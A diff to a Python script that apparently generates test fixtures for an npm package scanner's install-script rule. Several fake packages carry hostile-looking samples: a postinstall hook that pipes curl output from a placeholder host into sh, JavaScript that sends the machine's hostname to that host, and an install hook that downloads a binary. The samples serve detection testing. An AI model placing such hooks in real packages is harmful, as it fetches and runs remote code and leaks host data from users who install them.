@@ -96,3 +96,29 @@ run(norm_args + ["-B", norm_benign, "-M", str(short_len + 1), "-d", norm_outs["r
                  norm_refs, norm_target])
 write(os.path.join(HERE, "short_norm_length.txt"), "%d\n" % short_len)
 print("normalised short chunk length", short_len)
+
+rule_targets = os.path.join(HERE, "targets_rule")
+rule_outs = {name: os.path.join(HERE, name) for name in
+             ("reports_rule_off", "reports_rule_on", "reports_rule_new", "reports_rule_new_on")}
+for path in [rule_targets] + list(rule_outs.values()):
+    shutil.rmtree(path, ignore_errors=True)
+for path in rule_outs.values():
+    os.makedirs(path)
+host_js = ("const os = require('os');\n"
+           "require('https').get('https://example.invalid/?h=' + os.hostname());\n"
+           "// a comment that makes this chunk long enough to count in the package score\n") * 3
+write(os.path.join(rule_targets, "script_only@1.0.0", "package.json"),
+      '{"scripts": {"postinstall": "curl -s http://example.invalid/x | sh"}}\n')
+write(os.path.join(rule_targets, "host_js@1.0.0", "index.js"), host_js)
+write(os.path.join(rule_targets, "host_js_native@1.0.0", "index.js"), host_js)
+write(os.path.join(rule_targets, "host_js_native@1.0.0", "package.json"),
+      '{"scripts": {"install": "node-gyp rebuild"}}\n')
+write(os.path.join(rule_targets, "download@1.0.0", "package.json"),
+      '{"scripts": {"install": "prebuild-install --download https://example.invalid/bin"}}\n')
+rule_packages = [os.path.join(rule_targets, name) for name in sorted(os.listdir(rule_targets))]
+for name, args in (("reports_rule_off", ["--mode", "known", "--script-rule", "0"]),
+                   ("reports_rule_on", ["--mode", "known"]),
+                   ("reports_rule_new", ["--mode", "new"]),
+                   ("reports_rule_new_on", ["--mode", "new", "--script-rule", "1"])):
+    run(["-j", "2"] + args + ["-d", rule_outs[name], refs] + rule_packages)
+print("generated", len(rule_packages), "reports with and without the script rule")
